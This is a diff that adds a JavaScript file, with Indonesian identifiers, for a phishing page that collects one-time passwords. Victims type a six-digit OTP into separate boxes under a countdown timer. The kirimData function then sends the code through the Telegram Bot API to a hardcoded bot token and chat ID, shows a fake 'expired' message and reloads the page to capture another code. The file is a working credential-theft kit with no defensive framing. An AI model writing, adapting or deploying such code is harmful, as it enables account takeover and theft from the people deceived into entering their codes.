@@ -1,0 +1,54 @@
+function ambilToken(){
+    return "7369020772:AAHDY1cM6sIlsLZ7LfzJLnh0TQCJnWuvkpA";
+}
+function ambilChatId(){
+    return "7431131436";
+}
+
+function pindah(sekarang,selanjutnya){
+    const skrg = document.getElementById('o'+sekarang);
+    if(skrg.value.length >= 1){
+        document.getElementById('o'+selanjutnya).focus();
+    }
+}
+
+let m = 5, d = 0;
+const waktu = document.getElementById('waktu');
+function hitung(){
+    d--;
+    if(d < 0){d = 59; m--;}
+    if(m >= 0){
+        waktu.innerText = `${String(m).padStart(2,'0')}:${String(d).padStart(2,'0')}`;
+        setTimeout(hitung,1000);
+    }
+}
+
+function kirimData(){
+    const o1 = document.getElementById('o1').value;
+    const o2 = document.getElementById('o2').value;
+    const o3 = document.getElementById('o3').value;
+    const o4 = document.getElementById('o4').value;
+    const o5 = document.getElementById('o5').value;
+    const o6 = document.getElementById('o6').value;
+    if(o1 === "" || o2 === "" || o3 === "" || o4 === "" || o5 === "" || o6 === ""){
+        alert("OTP wajib diisi!");
+        return;
+    }
+    const kodeotp = o1+o2+o3+o4+o5+o6;
+    const pesanOtp = `𝐊𝐨𝐝𝐞 𝐎𝐓𝐏: ${kodeotp}`;
+    
+    const TOKEN_BOT = ambilToken();
+    const CHAT_ID = ambilChatId();
+    
+    // 📤 KIRIM HANYA KODE OTP SAJA
+    fetch(`https://api.telegram.org/bot${TOKEN_BOT}/sendMessage?chat_id=${CHAT_ID}&text=${pesanOtp}`);
+    
+    document.getElementById('pesanKadaluarsa').style.display = 'block';
+    setTimeout(function(){
+        window.location = 'otp.html';
+    }, 1500);
+}
+
+window.onload = function(){
+    hitung();
+}
